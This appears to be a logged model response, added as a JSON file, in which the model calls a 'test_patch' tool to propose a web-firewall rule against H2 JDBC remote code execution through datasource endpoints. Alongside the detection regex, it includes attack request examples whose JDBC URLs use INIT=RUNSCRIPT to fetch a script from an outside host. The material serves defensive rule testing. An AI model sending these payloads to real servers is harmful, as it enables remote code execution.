@@ -1,0 +1,122 @@
+{
+ "request_sha256": "1735e2c50f6276277e1a15fe707fdac056f61de224b8e3f187ccef57efbd711c",
+ "model_requested": "gemini-3.5-flash-lite",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "other",
+          "input_locations": [
+           "json_body",
+           "form_body"
+          ],
+          "legitimate_traffic": "Legitimate datasource configurations connecting to MySQL, PostgreSQL, or standard H2 databases without initialization/RCE directives.",
+          "capability": "Execute arbitrary code via H2 JDBC connection string initialization (INIT/RUNSCRIPT).",
+          "methods": [
+           "POST",
+           "PUT"
+          ],
+          "invariant": "H2 JDBC connections must not utilize initialization scripts or debug trace levels capable of code execution.",
+          "surface_scope": "several_routes",
+          "attacker_inputs": "POST request to datasource endpoints with JSON or form configuration containing malicious JDBC URL with INIT or RUNSCRIPT directives."
+         },
+         "rules": [
+          {
+           "path": "datasource",
+           "path_match": "route",
+           "rationale": "Block H2 JDBC RCE via malicious configuration or jdbc parameter containing INIT, RUNSCRIPT, or TRACE_LEVEL_SYSTEM_OUT directives.",
+           "conditions": [
+            {
+             "target": "ARGS:configuration",
+             "value": "(?i)(?:INIT\\s*=|RUNSCRIPT|TRACE_LEVEL_SYSTEM_OUT)",
+             "operator": "rx"
+            },
+            {
+             "target": "ARGS:jdbc",
+             "value": "(?i)(?:INIT\\s*=|RUNSCRIPT|TRACE_LEVEL_SYSTEM_OUT)",
+             "operator": "rx"
+            }
+           ],
+           "methods": [
+            "POST",
+            "PUT"
+           ]
+          }
+         ],
+         "benign_examples": [
+          {
+           "target": "/api/datasource/validate",
+           "content_type": "application/json",
+           "method": "POST",
+           "body": "{\"type\":\"mysql\",\"configuration\":\"{\\\"jdbc\\\":\\\"jdbc:mysql://localhost:3306/test\\\"}\"}"
+          },
+          {
+           "body": "{\"type\":\"h2\",\"configuration\":\"{\\\"jdbc\\\":\\\"jdbc:h2:mem:testdb\\\"}\"}",
+           "target": "/api/datasource/validate",
+           "content_type": "application/json",
+           "method": "POST"
+          }
+         ],
+         "attack_examples": [
+          {
+           "content_type": "application/json",
+           "method": "POST",
+           "body": "{\"type\":\"h2\",\"configuration\":\"{\\\"jdbc\\\":\\\"jdbc:h2:mem:testdb;TRACE_LEVEL_SYSTEM_OUT=3;INIT=RUNSCRIPT FROM 'http://172.28.64.1:7777/poc.sql'\\\"}\"}",
+           "target": "/api/datasource/validate"
+          },
+          {
+           "body": "{\"jdbc\":\"jdbc:h2:mem:testdb;INIT=RUNSCRIPT FROM 'http://attacker/poc.sql'\"}",
+           "content_type": "application/json",
+           "method": "POST",
+           "target": "/api/datasource/add"
+          },
+          {
+           "content_type": "application/x-www-form-urlencoded",
+           "target": "/api/datasource/test",
+           "body": "jdbc=jdbc%3Ah2%3Amem%3Atestdb%3BINIT%3DRUNSCRIPT+FROM+%27http%3A%2F%2Fattacker%2Fpoc.sql%27",
+           "method": "POST"
+          }
+         ]
+        },
+        "id": "call_2274563535819452855"
+       },
+       "thoughtSignature": "Es4HCssHAVjVB3uktWIYZg7DuDy0YTisw6BrL0jHPz5I3HKwWL/sZS1cJsQVy6pftg4qaph5qoDSPRq6UMv2VMLicFz1Q4DFG6ABy1QfbooiCxOn/tMIqDEEaFAlkyHszcsJpnw/tEUzsXYxvn3PKArfcTclQ7Y/xAwHdm3+XNIgpAaTrnNfmNSI6tPwVGclqDRdEWsyfUbvXzligX7BlZcVcfCYVnoIXN+5M7KwaFKrkGYdJUld0aQpP/yQoBLBJBWKgwPN3ldemlFTtqUB6IEBZEF/ZUe/VD1xFkg5/4ssekFGaQtSdzyPKssjWxYijj55bOUk1+zGjc8Nt5tLIO8fnTxSSJiloStBpqoFprRkohonVOObp9+BO3xAMJArL3DM6H9ne2X94dZctk4QL1I5i1o0uOnPz08ozhKEIbZse+Zx5y5FlyWaJqS2QqPJtxRVaaktnNDSiInq8kHOaVHEdYAecx6rFxGxbbKStRrs+56XO92saF8p74rmG0EwWsaNvp6hWrhufxOuvO/QoffxnN8Xvgd9Obz3Wz0CQS7Pdb3CoWSmpv/UaNSyfHZpECUs0CA2U+jJqk5NnhWLZ5RlX+ElPsBInCfLXh8mDWZLDaAEZmUxnLyo+SojWVUdUtsgnrhxzEmcL7l/T4YKD9CmanBbribvPBNw3D1CuEg8KjHJCLyTRoklPSo7O6aDcD8cgJB2cwrmHcwyHhg4vrS02z323OmzoOb3YNfReeung4pQJLtTrIax65T6iiQZYzKYuPsLSup45vB3AyUL4oQvDoOKIL6EZJ7aXp4tFTuBOpyvOYPDkS1wmVkZtwyKG97U3Af9eg3Ov9QHk1BauUfxTWuYxNEZAbwHvjvG74X09Ie8vONitepRcKGfgiwwpZbaALwhydIU+UVBjn322KtqZxtJDXl4Y2qdIzIaRVBFNcDn50I85VAfKQ24GUgNEhi90S66if7g9hZmRVT/USl3JIdxRD5/C6gCkhDXvX9GCsEFTN27MqcoQFAkwrj8YLSF5mVJXFIdQXWyCEiSlntlBT3ZtKoczbDgf9D7cU42Zv6jb+VDFQSOPT53Q2b/NVt/dE65t7ByfvFavEXDileF7tLvwpLbVJ5qLUyVpGQWGoBJRIY6f6iRBWspTqCprgle05rRoMsU35W5e12m9gXWSX7UPtr1fHfvlM/oZc1syZufYHxFFJeoW1x9/gKbP6Tt9jeJ1+G7bQLeKfTooafFnKT5RXCri3KtMqbt1v9AMhMFtHHuKFL8iFfjdGTS7AedqbuNR0jAxawM8Kd1Mbw="
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 11836,
+   "candidatesTokenCount": 668,
+   "totalTokenCount": 12713,
+   "cachedContentTokenCount": 8144,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 11836
+    }
+   ],
+   "cacheTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 8144
+    }
+   ],
+   "thoughtsTokenCount": 209,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "2UsUa7P9Bp6xvdIP1v708AU"
+ }
+}
